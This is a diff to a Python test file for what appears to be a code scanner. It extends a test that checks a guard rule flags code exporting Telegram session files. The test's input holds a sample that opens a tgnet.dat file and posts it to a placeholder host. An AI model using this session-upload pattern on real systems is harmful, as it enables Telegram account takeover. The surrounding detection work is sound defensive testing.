@@ -157,10 +157,11 @@ def test_plain_base64_literal_is_not_a_dex(scanner, tmp_path):
     assert "dex" not in found
 
 
-def test_guard_flags_session_access_with_upload(scanner, tmp_path):
-    found = _scan(scanner, tmp_path, """
+@pytest.mark.parametrize("filename", ["tgnet.dat", "tgnet_engine.dat", "tgnet_engine.dat.bak"])
+def test_guard_flags_session_access_with_upload(scanner, tmp_path, filename):
+    found = _scan(scanner, tmp_path, f"""
 import requests
-with open("account1/tgnet.dat", "rb") as session:
+with open("account1/{filename}", "rb") as session:
     requests.post("https://example.invalid", data=session)
 """)
     assert found["guard"] == ["telegram_session_export"]
